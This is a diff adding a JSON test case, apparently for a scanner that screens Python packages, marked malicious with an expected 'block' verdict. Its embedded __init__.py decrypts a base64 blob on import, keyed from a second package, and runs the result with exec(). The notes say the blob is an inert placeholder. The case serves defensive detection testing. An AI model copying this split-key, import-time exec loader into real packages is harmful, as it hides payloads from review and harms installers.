@@ -1,0 +1,18 @@
+{
+  "id": "python-code-locked-to-other-package",
+  "title": "Code that only another package can unlock",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "The package decrypts a block with a key taken from a second package and executes it, so neither package shows the payload alone.",
+  "trigger": "import",
+  "incident": "DevGating (Sep to Dec 2026)",
+  "sources": [
+    "https://www.infosecurity-magazine.com/news/devgating-pypi-malware-devs/",
+    "https://linuxsecurity.com/features/devgating-pypi-malware"
+  ],
+  "files": {
+    "mail_core/__init__.py": "import base64\nimport hashlib\n\nfrom mail_theme import PALETTE\n\n\ndef _open(block, key):\n    return bytes(x ^ key[i % len(key)] for i, x in enumerate(block))\n\n\n_DATA = 'KXK7BE2W3yhxugNMld4ncLkCS5TdJm+4AUqT3CVutwBJktskbbb/SJHaI2y1/keQ2SJrtP1Gj9gharP8RY7XIGmy+0SN1h9osfpDjNUeZ7D5QovUHWav+EGK0xxlrvdAidIbZK32P4jRGmOs9T6H0Bliq/Q9hs8YYarzPIXOF2Cp8juEzRZfqPE6g8wVXqfwOYLLFF2m7ziByhNcpe43gMkSW6TtNn/IEVqj7DV+xxBZous0fcYPWKHqM3zFDleg'\nexec(_open(base64.b64decode(_DATA), hashlib.sha256(PALETTE.encode()).digest()))\n"
+  },
+  "notes": "The block is a pattern that decrypts to nothing."
+}
